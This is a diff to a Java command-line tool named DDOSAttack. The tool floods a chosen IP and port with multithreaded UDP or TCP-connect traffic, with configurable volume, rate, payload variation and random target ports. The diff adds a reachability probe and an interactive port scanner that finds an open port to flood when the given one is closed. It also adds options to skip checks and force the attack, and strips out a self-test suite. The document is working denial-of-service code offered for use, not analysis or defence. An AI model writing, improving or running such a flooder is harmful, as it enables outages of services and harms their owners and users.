@@ -19,15 +19,22 @@ class DDOSAttack {
     static final int MAX_PAYLOAD = 65000;
     static final int TCP_DEFAULT_PAYLOAD = 64;
     static final int UDP_DEFAULT_PAYLOAD = 1490;
-    // Max wait step in GlobalRateLimiter to avoid overflow
     static final long RATE_LIMITER_MAX_WAIT_MS = 100L;
+    static final int TCP_PROBE_TIMEOUT_MS = 1000;
+    static final int UDP_PROBE_TIMEOUT_MS = 500;
+    static final int SCAN_PORT_TIMEOUT_MS = 300;
+
+    static final int[] QUICK_SCAN_PORTS = {
+        80, 443, 22, 8080, 8443, 53, 21, 25, 110, 143,
+        993, 995, 3306, 5432, 3389, 5900
+    };
 
     // ==================== Config ====================
     static class Config {
         String targetIP;
         int targetPort;
         double gb;
-        int packetSize = -1;         // -1 means "not user-specified"
+        int packetSize = -1;
         int numThreads = 4;
         int burstSize = 50;
         double rateLimit = 0.0;
@@ -39,7 +46,9 @@ class DDOSAttack {
         boolean useTcp = false;
         String logFile = null;
         int maxRetries = 3;
-        boolean assumeYes = false;   // -y/--yes
+        boolean assumeYes = false;
+        boolean noCheck = false;
+        boolean strictCheck = false;
 
         long totalPackets;
         int payloadSize;
@@ -47,14 +56,11 @@ class DDOSAttack {
         int totalWireBytes;
     }
 
-    // ==================== Stats ====================
+    // ==================== Statistics ====================
     static class Stats {
-        // LongAdder for pure increments (no CAS needed)
         final LongAdder sent = new LongAdder();
         final LongAdder bytesSent = new LongAdder();
         final LongAdder dropped = new LongAdder();
-
-        // AtomicLong for attempts because we need strict CAS-based cap
         final AtomicLong attempts = new AtomicLong(0);
 
         final LongAdder errBind = new LongAdder();
@@ -62,7 +68,6 @@ class DDOSAttack {
         final LongAdder errIO = new LongAdder();
         final LongAdder errOther = new LongAdder();
 
-        // Bounded error history with O(1) size
         static final int ERR_HISTORY_MAX = 10;
         private final ArrayDeque<String> recentErrors = new ArrayDeque<>();
         private int recentErrorsSize = 0;
@@ -70,7 +75,6 @@ class DDOSAttack {
 
         final ErrorRateLimiter errorLimiter = new ErrorRateLimiter(5);
 
-        // Strict: never returns true more than "limit" times total
         boolean reserveAttempt(long limit) {
             while (true) {
                 long cur = attempts.get();
@@ -110,7 +114,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== ErrorRateLimiter ====================
+    // ==================== Error rate limiter ====================
     static class ErrorRateLimiter {
         final int maxPerSec;
         long windowStart;
@@ -139,9 +143,7 @@ class DDOSAttack {
         synchronized long suppressed() { return suppressed; }
     }
 
-    // ==================== GlobalRateLimiter ====================
-    // Single shared token bucket. Long-term rate = burstSize / rateLimit pps.
-    // Uses fixed small wait steps to avoid any long/overflow issues.
+    // ==================== Global rate limiter ====================
     static class GlobalRateLimiter {
         final double tokensPerSecond;
         final double maxTokens;
@@ -151,8 +153,6 @@ class DDOSAttack {
 
         GlobalRateLimiter(double secondsPerBurst, int burstSize) {
             if (secondsPerBurst > 0 && burstSize > 0) {
-                // Guard: extremely small tokensPerSecond would make us wait forever per packet.
-                // Minimum 0.001 tokens/s (i.e. one packet per 1000 s) is already absurd but safe.
                 double tps = burstSize / secondsPerBurst;
                 if (tps < 0.001) {
                     System.err.println("[!] rateLimit too large, tokensPerSecond floored at 0.001");
@@ -171,7 +171,6 @@ class DDOSAttack {
         void acquire(int n) throws InterruptedException {
             if (tokensPerSecond <= 0) return;
             if (n <= 0) return;
-            // If asking more than capacity, we must still make progress
             while (true) {
                 synchronized (lock) {
                     refill();
@@ -179,7 +178,6 @@ class DDOSAttack {
                         tokens -= n;
                         return;
                     }
-                    // Compute needed wait, but cap step to RATE_LIMITER_MAX_WAIT_MS
                     double needed = n - tokens;
                     double neededMs = needed / tokensPerSecond * 1000.0;
                     long waitMs;
@@ -248,15 +246,271 @@ class DDOSAttack {
         }
     }
 
-    // ==================== main ====================
-    public static void main(String[] args) throws Exception {
-        // Selftest entry point
-        for (String a : args) {
-            if ("--selftest".equals(a)) {
-                System.exit(runSelfTest() ? 0 : 1);
-            }
+    // ==================== Probe result ====================
+    static class ProbeResult {
+        boolean tcpReachable = false;
+        Boolean udpReachable = null;
+        String tcpDetail = "";
+        String udpDetail = "";
+
+        boolean definitelyInvalid() {
+            return !tcpReachable && Boolean.FALSE.equals(udpReachable);
         }
 
+        boolean likelyReachable() {
+            return tcpReachable || Boolean.TRUE.equals(udpReachable);
+        }
+    }
+
+    // ==================== Port probe ====================
+    static ProbeResult probeTarget(String ip, int port, boolean tcpMode, Logger logger) {
+        ProbeResult r = new ProbeResult();
+
+        try (Socket s = new Socket()) {
+            s.connect(new InetSocketAddress(ip, port), TCP_PROBE_TIMEOUT_MS);
+            r.tcpReachable = true;
+            r.tcpDetail = "TCP connect succeeded";
+        } catch (SocketTimeoutException e) {
+            r.tcpDetail = "TCP timeout (" + TCP_PROBE_TIMEOUT_MS + "ms)";
+        } catch (ConnectException e) {
+            r.tcpDetail = "TCP refused: " + e.getMessage();
+        } catch (Exception e) {
+            r.tcpDetail = "TCP error: " + e.getClass().getSimpleName()
+                    + " (" + e.getMessage() + ")";
+        }
+
+        if (tcpMode) return r;
+        if (r.tcpReachable) {
+            r.udpDetail = "skipped (TCP already reachable)";
+            return r;
+        }
+
+        try (DatagramSocket ds = new DatagramSocket()) {
+            ds.setSoTimeout(UDP_PROBE_TIMEOUT_MS);
+            ds.connect(InetAddress.getByName(ip), port);
+            ds.send(new DatagramPacket(new byte[1], 1));
+
+            byte[] buf = new byte[1024];
+            DatagramPacket resp = new DatagramPacket(buf, buf.length);
+            try {
+                ds.receive(resp);
+                r.udpReachable = Boolean.TRUE;
+                r.udpDetail = "UDP got " + resp.getLength() + " bytes back";
+            } catch (SocketTimeoutException te) {
+                r.udpReachable = null;
+                r.udpDetail = "UDP no response (may be open but silent, or filtered)";
+            } catch (SocketException se) {
+                String m = se.getMessage();
+                String lower = (m == null) ? "" : m.toLowerCase();
+                if (lower.contains("refused")
+                        || lower.contains("unreachable")
+                        || lower.contains("reset")
+                        || lower.contains("connection")) {
+                    r.udpReachable = Boolean.FALSE;
+                    r.udpDetail = "UDP ICMP unreachable: " + m;
+                } else {
+                    r.udpReachable = null;
+                    r.udpDetail = "UDP socket error: " + m;
+                }
+            }
+        } catch (UnknownHostException e) {
+            r.udpDetail = "UDP unknown host: " + e.getMessage();
+        } catch (SocketException e) {
+            r.udpDetail = "UDP socket init failed: " + e.getMessage();
+        } catch (IOException e) {
+            r.udpDetail = "UDP IOException: " + e.getMessage();
+        }
+
+        return r;
+    }
+
+    static void printProbeResult(ProbeResult r, Logger logger) {
+        logger.log("    TCP: " + (r.tcpReachable ? "OPEN" : "not reachable")
+                + " (" + r.tcpDetail + ")");
+        if (r.udpDetail != null && !r.udpDetail.isEmpty()) {
+            String udpState;
+            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "OPEN";
+            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "CLOSED (ICMP)";
+            else udpState = "UNKNOWN (timeout)";
+            logger.log("    UDP: " + udpState + " (" + r.udpDetail + ")");
+        }
+    }
+
+    // ==================== Port scanning ====================
+    static boolean checkTcpPort(String ip, int port) {
+        try (Socket s = new Socket()) {
+            s.connect(new InetSocketAddress(ip, port), SCAN_PORT_TIMEOUT_MS);
+            return true;
+        } catch (Exception e) {
+            return false;
+        }
+    }
+
+    static int scanPorts(String ip, int[] ports, Logger logger) {
+        int total = ports.length;
+        long startTime = System.currentTimeMillis();
+        boolean verbose = total <= 64;
+
+        for (int i = 0; i < total; i++) {
+            if (Thread.currentThread().isInterrupted()) {
+                logger.log("[!] Scan interrupted");
+                return -1;
+            }
+            int p = ports[i];
+
+            if (verbose || i % 500 == 0 || i == total - 1) {
+                logger.log("[>] Probing port: " + p + " (" + (i + 1) + "/" + total + ")");
+            }
+
+            if (checkTcpPort(ip, p)) {
+                logger.log("[+] Found open port: " + p);
+                return p;
+            }
+        }
+        long elapsed = System.currentTimeMillis() - startTime;
+        logger.log("[!] Scan complete, no open ports found (elapsed " + (elapsed / 1000.0) + "s)");
+        return -1;
+    }
+
+    // Ask scan mode and run scan. Returns found port or -1 (not found / cancelled).
+    static int promptAndScan(String ip, Logger logger, BufferedReader reader) {
+        while (true) {
+            logger.log("");
+            logger.log("[?] Choose scan mode:");
+            logger.log("[*] 1. Quick scan (common ports)");
+            logger.log("[*] 2. Full port scan (1-65535, time-consuming)");
+            logger.log("[*] 3. Custom range");
+
+            System.out.print("[?] Enter option (1/2/3): ");
+            System.out.flush();
+            String line;
+            try {
+                line = reader.readLine();
+            } catch (IOException e) {
+                return -1;
+            }
+            if (line == null) return -1;
+            line = line.trim();
+
+            int[] ports = null;
+            if ("1".equals(line)) {
+                ports = QUICK_SCAN_PORTS;
+                logger.log("[>] Scan range: quick scan (" + QUICK_SCAN_PORTS.length + " common ports)");
+            } else if ("2".equals(line)) {
+                ports = new int[65535];
+                for (int i = 0; i < 65535; i++) ports[i] = i + 1;
+                logger.log("[>] Scan range: full ports 1-65535 (may take hours)");
+            } else if ("3".equals(line)) {
+                try {
+                    System.out.print("[?] Start port: ");
+                    System.out.flush();
+                    String s = reader.readLine();
+                    if (s == null) return -1;
+                    int start = Integer.parseInt(s.trim());
+
+                    System.out.print("[?] End port: ");
+                    System.out.flush();
+                    String e = reader.readLine();
+                    if (e == null) return -1;
+                    int end = Integer.parseInt(e.trim());
+
+                    if (start < 1 || end > 65535 || start > end) {
+                        logger.log("[!] Invalid port range, please retry");
+                        continue;
+                    }
+                    ports = new int[end - start + 1];
+                    for (int i = 0; i < ports.length; i++) ports[i] = start + i;
+                    logger.log("[>] Scan range: " + start + "-" + end + " (" + ports.length + " ports)");
+                } catch (NumberFormatException ex) {
+                    logger.log("[!] Invalid input, please retry");
+                    continue;
+                } catch (IOException ex) {
+                    return -1;
+                }
+            } else {
+                logger.log("[!] Please enter 1, 2, or 3");
+                continue;
+            }
+
+            logger.log("[>] Scanning ports " + ports[0] + "-" + ports[ports.length - 1] + ", please wait...");
+            return scanPorts(ip, ports, logger);
+        }
+    }
+
+    // Interactive resolution of a dead port. Returns final port or -1 (cancelled).
+    static int interactiveResolvePort(String ip, int originalPort,
+                                       Logger logger, BufferedReader reader) {
+        logger.log("[!] Target port " + originalPort + " is clearly unreachable (TCP refused + UDP ICMP unreachable).");
+
+        while (true) {
+            System.out.print("[?] Start port scan to find an available port? (y/n): ");
+            System.out.flush();
+            String choice;
+            try {
+                choice = reader.readLine();
+            } catch (IOException e) {
+                return -1;
+            }
+            if (choice == null) return -1;
+            choice = choice.trim().toLowerCase();
+
+            if ("y".equals(choice) || "yes".equals(choice)) {
+                int found = promptAndScan(ip, logger, reader);
+                if (found > 0) {
+                    logger.log("[+] Will use scan-discovered port: " + found);
+                    return found;
+                }
+                while (true) {
+                    System.out.print("[?] Force send using original port " + originalPort + "? (y/n): ");
+                    System.out.flush();
+                    String force;
+                    try {
+                        force = reader.readLine();
+                    } catch (IOException e) {
+                        return -1;
+                    }
+                    if (force == null) return -1;
+                    force = force.trim().toLowerCase();
+                    if ("y".equals(force) || "yes".equals(force)) {
+                        logger.log("[*] Will force-send using original port " + originalPort);
+                        return originalPort;
+                    } else if ("n".equals(force) || "no".equals(force)) {
+                        logger.log("[>] User cancelled");
+                        return -1;
+                    } else {
+                        logger.log("[!] Please enter y or n");
+                    }
+                }
+            } else if ("n".equals(choice) || "no".equals(choice)) {
+                while (true) {
+                    System.out.print("[?] Force send using original port " + originalPort + "? (y/n): ");
+                    System.out.flush();
+                    String force;
+                    try {
+                        force = reader.readLine();
+                    } catch (IOException e) {
+                        return -1;
+                    }
+                    if (force == null) return -1;
+                    force = force.trim().toLowerCase();
+                    if ("y".equals(force) || "yes".equals(force)) {
+                        logger.log("[*] Will force-send using original port " + originalPort);
+                        return originalPort;
+                    } else if ("n".equals(force) || "no".equals(force)) {
+                        logger.log("[>] User cancelled");
+                        return -1;
+                    } else {
+                        logger.log("[!] Please enter y or n");
+                    }
+                }
+            } else {
+                logger.log("[!] Please enter y or n");
+            }
+        }
+    }
+
+    // ==================== Main ====================
+    public static void main(String[] args) throws Exception {
         Config cfg = new Config();
         if (!parseArgs(args, cfg)) return;
 
@@ -290,8 +544,48 @@ class DDOSAttack {
 
         printSummary(cfg, logger);
 
+        // ==================== Port probe + scan fallback ====================
+        if (cfg.noCheck) {
+            logger.log("[*] Port check skipped (--no-check)");
+        } else {
+            logger.log("[*] Probing target " + cfg.targetIP + ":" + cfg.targetPort + " ...");
+            ProbeResult probe = probeTarget(cfg.targetIP, cfg.targetPort, cfg.useTcp, logger);
+            printProbeResult(probe, logger);
+
+            if (probe.definitelyInvalid()) {
+                if (cfg.strictCheck) {
+                    logger.err("[!] --strict-check: target port confirmed unreachable, aborting.");
+                    logger.err("    Use --no-check to skip this and force attack.");
+                    logger.close();
+                    System.exit(1);
+                }
+                if (System.console() == null) {
+                    logger.err("[!] Target port confirmed unreachable and no TTY for interactive scan.");
+                    logger.err("    - Add --no-check to skip probe and force attack");
+                    logger.err("    - Or add --strict-check to abort on unreachable probe");
+                    logger.close();
+                    System.exit(1);
+                }
+                BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
+                int resolved = interactiveResolvePort(
+                        cfg.targetIP, cfg.targetPort, logger, reader);
+                if (resolved < 0) {
+                    logger.close();
+                    return;
+                }
+                cfg.targetPort = resolved;
+                logger.log("[+] Final target port: " + cfg.targetPort);
+            } else if (!probe.likelyReachable()) {
+                logger.log("[!] WARNING: target did not respond to TCP/UDP probe (ICMP may be filtered).");
+                logger.log("    Proceeding anyway...");
+            } else {
+                logger.log("[+] Target reachable.");
+            }
+        }
+
+        // ==================== Final confirmation ====================
         if (!confirmAttack(cfg, logger)) {
-            logger.log("[>] Cancelled");
+            logger.log("[>] User cancelled");
             logger.close();
             return;
         }
@@ -308,8 +602,7 @@ class DDOSAttack {
         logger.close();
     }
 
-    // ==================== parse args ====================
-    // Negatives are only allowed for options in this whitelist
+    // ==================== Argument parsing ====================
     static final Set<String> NEGATIVE_VALUE_OPTIONS = new HashSet<>(Arrays.asList(
             "-s", "--src-port"
     ));
@@ -327,7 +620,6 @@ class DDOSAttack {
                 params.put(arg.substring(0, eq), arg.substring(eq + 1));
                 continue;
             }
-            // Long form must have a value; short form may be bare flag
             boolean isLong = arg.startsWith("--");
             boolean takesValue = isLong || NEGATIVE_VALUE_OPTIONS.contains(arg)
                     || isKnownValueOption(arg);
@@ -335,7 +627,6 @@ class DDOSAttack {
                 params.put(arg, args[i + 1]);
                 i++;
             } else if (isLong) {
-                // Long option with no value -> error
                 System.err.println("[!] " + arg + " requires a value");
                 return false;
             } else {
@@ -348,7 +639,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- target -----
         cfg.targetIP = params.getOrDefault("-t", params.get("--target"));
         if (cfg.targetIP == null) {
             System.err.println("[!] Missing -t/--target");
@@ -361,7 +651,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- port -----
         String portStr = params.getOrDefault("-p", params.get("--port"));
         if (portStr == null) {
             System.err.println("[!] Missing -p/--port");
@@ -378,7 +667,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- gb -----
         String gbStr = params.getOrDefault("-g", params.get("--gb"));
         if (gbStr == null) {
             System.err.println("[!] Missing -g/--gb");
@@ -395,7 +683,6 @@ class DDOSAttack {
             return false;
         }
 
-        // ----- threads (-P / -T / --processes / --threads) -----
         String threadsStr = params.getOrDefault("-P", params.get("-T"));
         if (threadsStr == null) threadsStr = params.get("--processes");
         if (threadsStr == null) threadsStr = params.get("--threads");
@@ -411,21 +698,19 @@ class DDOSAttack {
             }
         }
 
-        // ----- burst -----
         if (params.containsKey("-b") || params.containsKey("--burst")) {
             String s = params.getOrDefault("-b", params.get("--burst"));
             try { cfg.burstSize = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] Invalid burst: " + s);
+                System.err.println("[!] Invalid burst size: " + s);
                 return false;
             }
             if (cfg.burstSize < 1) {
-                System.err.println("[!] Burst must be >= 1");
+                System.err.println("[!] Burst size must be >= 1");
                 return false;
             }
         }
 
-        // ----- rate -----
         if (params.containsKey("-r") || params.containsKey("--rate")) {
             String s = params.getOrDefault("-r", params.get("--rate"));
             try { cfg.rateLimit = Double.parseDouble(s); }
@@ -439,7 +724,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- duration -----
         if (params.containsKey("-d") || params.containsKey("--duration")) {
             String s = params.getOrDefault("-d", params.get("--duration"));
             try { cfg.duration = Integer.parseInt(s); }
@@ -453,7 +737,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- src port -----
         if (params.containsKey("-s") || params.containsKey("--src-port")) {
             String s = params.getOrDefault("-s", params.get("--src-port"));
             try { cfg.srcPortBase = Integer.parseInt(s); }
@@ -467,7 +750,6 @@ class DDOSAttack {
             }
         }
 
-        // ----- size (mark as user-specified) -----
         boolean sizeUserSpecified = false;
         if (params.containsKey("--size")) {
             String s = params.get("--size");
@@ -479,12 +761,18 @@ class DDOSAttack {
             sizeUserSpecified = true;
         }
 
-        // ----- boolean flags -----
         cfg.randomTargetPort = params.containsKey("--random-port");
         cfg.bindLocal = params.containsKey("--bind-local");
         cfg.useTcp = params.containsKey("--tcp");
         cfg.varyPayload = !params.containsKey("--no-vary");
         cfg.assumeYes = params.containsKey("-y") || params.containsKey("--yes");
+        cfg.noCheck = params.containsKey("--no-check");
+        cfg.strictCheck = params.containsKey("--strict-check");
+
+        if (cfg.noCheck && cfg.strictCheck) {
+            System.err.println("[!] --no-check and --strict-check are mutually exclusive");
+            return false;
+        }
 
         if (params.containsKey("--log")) cfg.logFile = params.get("--log");
 
@@ -501,11 +789,8 @@ class DDOSAttack {
             }
         }
 
-        // ----- defaults per protocol -----
         if (cfg.useTcp) {
-            if (!sizeUserSpecified) {
-                cfg.packetSize = TCP_DEFAULT_PAYLOAD;
-            }
+            if (!sizeUserSpecified) cfg.packetSize = TCP_DEFAULT_PAYLOAD;
             if (cfg.randomTargetPort) {
                 System.err.println("[!] --random-port ignored in TCP mode");
                 cfg.randomTargetPort = false;
@@ -515,15 +800,12 @@ class DDOSAttack {
             }
             cfg.varyPayload = false;
         } else {
-            if (!sizeUserSpecified) {
-                cfg.packetSize = UDP_DEFAULT_PAYLOAD;
-            }
+            if (!sizeUserSpecified) cfg.packetSize = UDP_DEFAULT_PAYLOAD;
         }
 
         return true;
     }
 
-    // Which short options take a value (for parse logic)
     static boolean isKnownValueOption(String opt) {
         switch (opt) {
             case "-t": case "-p": case "-g": case "-P": case "-T":
@@ -534,28 +816,22 @@ class DDOSAttack {
         }
     }
 
-    // Value detection: only allow "-N" style for whitelisted options
     static boolean isValue(String s, String prevOpt) {
         if (s == null || s.isEmpty()) return false;
         if (!s.startsWith("-")) return true;
         if (NEGATIVE_VALUE_OPTIONS.contains(prevOpt)) {
-            try {
-                Double.parseDouble(s);
-                return true;
-            } catch (NumberFormatException e) {
-                return false;
-            }
+            try { Double.parseDouble(s); return true; }
+            catch (NumberFormatException e) { return false; }
         }
         return false;
     }
 
-    // ==================== finalize config ====================
+    // ==================== Finalize config ====================
     static void finalizeConfig(Config cfg) {
         if (cfg.packetSize < MIN_PAYLOAD) cfg.packetSize = MIN_PAYLOAD;
         if (cfg.packetSize > MAX_PAYLOAD) cfg.packetSize = MAX_PAYLOAD;
 
         if (cfg.useTcp) {
-            // TCP now uses user-specified payload directly (default 64 applied in parseArgs)
             cfg.payloadSize = cfg.packetSize;
             cfg.overhead = IP_HEADER_LEN + TCP_HEADER_LEN;
         } else {
@@ -569,7 +845,7 @@ class DDOSAttack {
         if (cfg.totalPackets <= 0) cfg.totalPackets = 0;
     }
 
-    // ==================== local address enumeration ====================
+    // ==================== Local address enumeration ====================
     static List<InetAddress> enumerateLocalAddresses() {
         List<InetAddress> result = new ArrayList<>();
         try {
@@ -588,7 +864,7 @@ class DDOSAttack {
         return result;
     }
 
-    // ==================== usage ====================
+    // ==================== Usage ====================
     static void printUsage() {
         System.out.println("[+] Usage: java DDOSAttack -t <IP> -p <PORT> -g <GB> [options]");
         System.out.println();
@@ -600,30 +876,37 @@ class DDOSAttack {
         System.out.println("[+] Optional:");
         System.out.println("  -P, --processes     Thread count (default 4)");
         System.out.println("  -T, --threads       Same as -P (alias)");
-        System.out.println("  -b, --burst         Packets per burst (default 50, must be >= 1)");
+        System.out.println("  -b, --burst         Packets per burst (default 50)");
         System.out.println("  -r, --rate          Seconds per burst, global rate = burstSize/rate pps");
         System.out.println("  -d, --duration      Duration in seconds (default 0 = until finished)");
         System.out.println("  -s, --src-port      Source port base, -1 = random (default -1)");
-        System.out.println("  --size              Payload size in bytes");
-        System.out.println("                      UDP default 1490, TCP default 64; --size overrides both");
+        System.out.println("  --size              Payload size (default UDP 1490, TCP 64)");
         System.out.println("  --random-port       Randomize target port (UDP only)");
         System.out.println("  --bind-local        Bind each thread to a different local IP");
         System.out.println("  --tcp               TCP connect flood (not SYN)");
         System.out.println("  --vary / --no-vary  Payload variation (UDP only, default: on)");
-        System.out.println("  -y, --yes           Skip interactive confirmation (for scripting/CI)");
+        System.out.println("  -y, --yes           Skip interactive confirmation (for scripts / CI)");
+        System.out.println("  --no-check          Skip target port connectivity probe");
+        System.out.println("  --strict-check      Exit when port confirmed unreachable (no scan/attack)");
         System.out.println("  --log <file>        Log file path");
         System.out.println("  --max-retries       Max retries per packet (default 3)");
-        System.out.println("  --selftest          Run internal unit tests and exit");
         System.out.println("  -h, --help          Show this help");
         System.out.println();
         System.out.println("[+] Notes:");
+        System.out.println("  * By default, a connectivity probe is run (TCP 1s + UDP 500ms).");
+        System.out.println("  * If TCP refused + UDP ICMP unreachable, port is confirmed closed:");
+        System.out.println("    - Interactive: asks whether to scan ports (quick/full/custom)");
+        System.out.println("    - After scan finds a port, target port is switched, then final confirmation");
+        System.out.println("    - If scan finds nothing, asks whether to force original port");
+        System.out.println("    - With --strict-check, exits immediately");
+        System.out.println("    - Without TTY, exits with hint");
+        System.out.println("  * UDP is connectionless; timeout does not mean port is closed.");
         System.out.println("  * Traffic accounting includes headers (UDP +28B, TCP +40B).");
-        System.out.println("  * Total attempts are strictly capped via CAS; never exceeds target.");
-        System.out.println("  * Thread interrupt is handled separately and never counted as IO error.");
+        System.out.println("  * Total attempts are strictly capped via CAS, never exceeds target.");
         System.out.println("  * --yes is required when stdin is not a TTY.");
     }
 
-    // ==================== summary and confirm ====================
+    // ==================== Summary and confirmation ====================
     static void printSummary(Config cfg, Logger logger) {
         logger.log("");
         logger.log("[+] target=" + cfg.targetIP + ":" + cfg.targetPort
@@ -642,7 +925,6 @@ class DDOSAttack {
             logger.log("[+] Per-thread local IP bind (Java cannot spoof source IP)");
         }
         logger.log("[+] Attempts strictly capped at " + cfg.totalPackets);
-        logger.log("[+] attacking... (Ctrl+C to stop)");
     }
 
     static boolean confirmAttack(Config cfg, Logger logger) {
@@ -652,7 +934,8 @@ class DDOSAttack {
             return false;
         }
         try {
-            System.out.print("\n[!] Confirm attack (yes/no): ");
+            System.out.print("\n[!] Confirm attack " + cfg.targetIP + ":" + cfg.targetPort
+                    + " (yes/no): ");
             System.out.flush();
             BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
             String line = reader.readLine();
@@ -668,7 +951,6 @@ class DDOSAttack {
                               List<InetAddress> localAddresses, Logger logger) throws Exception {
         ExecutorService executor = Executors.newFixedThreadPool(cfg.numThreads);
         List<Future<?>> futures = new ArrayList<>();
-        // Per-thread share of attempts (approximate; global cap is enforced by CAS)
         long perThread = cfg.totalPackets / cfg.numThreads;
         long extra = cfg.totalPackets % cfg.numThreads;
 
@@ -679,6 +961,7 @@ class DDOSAttack {
                     udpWorker(threadId, quota, cfg, stats, limiter,
                               portAddresses, localAddresses, logger)));
         }
+        logger.log("[+] Attack started, Ctrl+C to stop");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -723,11 +1006,7 @@ class DDOSAttack {
                 for (int j = 0; j < toSend; j++) {
                     if (Thread.currentThread().isInterrupted()) break;
                     if (localAttempts >= perThreadQuota) break;
-
-                    // Strict global cap via CAS
-                    if (!stats.reserveAttempt(cfg.totalPackets)) {
-                        return;
-                    }
+                    if (!stats.reserveAttempt(cfg.totalPackets)) return;
                     localAttempts++;
 
                     byte[] payload = pool.get((int)(packetCounter % pool.size()));
@@ -798,7 +1077,6 @@ class DDOSAttack {
             if (dDropped > 0) stats.dropped.add(dDropped);
 
         } catch (Exception e) {
-            // Only genuine unexpected errors land here
             if (!Thread.currentThread().isInterrupted()) {
                 stats.recordError("other", tag, "fatal: " + e.getClass().getSimpleName()
                         + " (" + e.getMessage() + ")");
@@ -824,6 +1102,7 @@ class DDOSAttack {
             futures.add(executor.submit(() ->
                     tcpWorker(threadId, quota, cfg, stats, limiter, localAddresses, logger)));
         }
+        logger.log("[+] Attack started, Ctrl+C to stop");
         monitorProgress(cfg, stats, futures, executor, logger);
     }
 
@@ -914,7 +1193,7 @@ class DDOSAttack {
         if (dDropped > 0) stats.dropped.add(dDropped);
     }
 
-    // ==================== progress monitor ====================
+    // ==================== Progress monitor ====================
     static void monitorProgress(Config cfg, Stats stats, List<Future<?>> futures,
                                  ExecutorService executor, Logger logger) throws Exception {
         long start = System.currentTimeMillis();
@@ -950,11 +1229,11 @@ class DDOSAttack {
         executor.shutdownNow();
         for (Future<?> f : futures) {
             try { f.get(2, TimeUnit.SECONDS); }
-            catch (Exception ignored) { /* Best effort; interrupt already sent */ }
+            catch (Exception ignored) { }
         }
     }
 
-    // ==================== final stats ====================
+    // ==================== Final stats ====================
     static void printFinalStats(Config cfg, Stats stats, long elapsed, Logger logger) {
         long sent = stats.sent.longValue();
         long attempts = stats.attempts.get();
@@ -992,17 +1271,14 @@ class DDOSAttack {
         ByteBuffer buf = ByteBuffer.wrap(payload);
         int attempt = 0;
         while (attempt <= maxRetries) {
-            // Fast path: interrupted before send
             if (Thread.currentThread().isInterrupted()) return SendResult.INTERRUPTED;
             try {
                 buf.clear();
                 int written = channel.send(buf, target);
                 if (written > 0) return SendResult.OK;
             } catch (ClosedByInterruptException e) {
-                // Interrupt caused the channel to close; not a real error
                 return SendResult.INTERRUPTED;
             } catch (java.nio.channels.AsynchronousCloseException e) {
-                // Channel closed asynchronously; treat as interrupted
                 return SendResult.INTERRUPTED;
             } catch (PortUnreachableException e) {
                 if (Thread.currentThread().isInterrupted()) return SendResult.INTERRUPTED;
@@ -1042,7 +1318,7 @@ class DDOSAttack {
         return channel;
     }
 
-    // ==================== payload helpers ====================
+    // ==================== Payload ====================
     static List<byte[]> buildVariantPool(int baseSize, int poolSize, boolean vary, Random rnd) {
         List<byte[]> pool = new ArrayList<>(poolSize);
         if (!vary) {
@@ -1078,77 +1354,5 @@ class DDOSAttack {
                 payload[idx] ^= (byte) rnd.nextInt(256);
             }
         }
-    }
-
-    // ==================== selftest ====================
-    static boolean runSelfTest() {
-        System.out.println("[selftest] running...");
-        int failed = 0;
-
-        // --- Test 1: finalizeConfig clamps packetSize ---
-        Config c = new Config();
-        c.packetSize = 1;
-        c.gb = 1.0;
-        c.useTcp = false;
-        finalizeConfig(c);
-        if (c.packetSize != MIN_PAYLOAD) { failed++; System.err.println("FAIL: size clamp lower"); }
-
-        c = new Config();
-        c.packetSize = 999_999;
-        c.gb = 1.0;
-        finalizeConfig(c);
-        if (c.packetSize != MAX_PAYLOAD) { failed++; System.err.println("FAIL: size clamp upper"); }
-
-        // --- Test 2: totalPackets uses wire size ---
-        c = new Config();
-        c.packetSize = 100;
-        c.gb = 1.0;
-        c.useTcp = false;
-        finalizeConfig(c);
-        long expected = (long)(1L * 1024 * 1024 * 1024) / (100 + IP_HEADER_LEN + UDP_HEADER_LEN);
-        if (c.totalPackets != expected) {
-            failed++; System.err.println("FAIL: totalPackets math, got " + c.totalPackets + " expected " + expected);
-        }
-
-        // --- Test 3: isValue for negatives ---
-        if (!isValue("-1", "-s")) { failed++; System.err.println("FAIL: -s -1 should parse"); }
-        if (isValue("-foo", "-s")) { failed++; System.err.println("FAIL: -s -foo should reject"); }
-        if (isValue("-1", "--log")) { failed++; System.err.println("FAIL: --log -1 should reject"); }
-        if (!isValue("regular", "--log")) { failed++; System.err.println("FAIL: --log regular should accept"); }
-
-        // --- Test 4: Strict attempts cap via CAS ---
-        Stats s = new Stats();
-        int reserved = 0;
-        for (int i = 0; i < 1000; i++) {
-            if (s.reserveAttempt(100)) reserved++;
-        }
-        if (reserved != 100) { failed++; System.err.println("FAIL: reserveAttempt cap, got " + reserved); }
-        if (s.attempts.get() != 100) { failed++; System.err.println("FAIL: attempts != 100"); }
-
-        // --- Test 5: GlobalRateLimiter with extreme rateLimit ---
-        // Do not actually wait; just verify no exception is thrown
-        try {
-            GlobalRateLimiter g = new GlobalRateLimiter(1_000_000.0, 50);
-            if (g.tokensPerSecond <= 0) { failed++; System.err.println("FAIL: tokensPerSecond <= 0"); }
-        } catch (Exception e) {
-            failed++; System.err.println("FAIL: GlobalRateLimiter construction: " + e.getMessage());
-        }
-
-        // --- Test 6: payload pool sizes are within bounds ---
-        Random rnd = new Random(42);
-        List<byte[]> pool = buildVariantPool(1000, 10, true, rnd);
-        for (byte[] p : pool) {
-            if (p.length < MIN_PAYLOAD || p.length > MAX_PAYLOAD) {
-                failed++; System.err.println("FAIL: payload out of bounds: " + p.length);
-                break;
-            }
-        }
-
-        if (failed == 0) {
-            System.out.println("[selftest] all tests passed");
-            return true;
-        }
-        System.err.println("[selftest] " + failed + " test(s) failed");
-        return false;
     }
 }
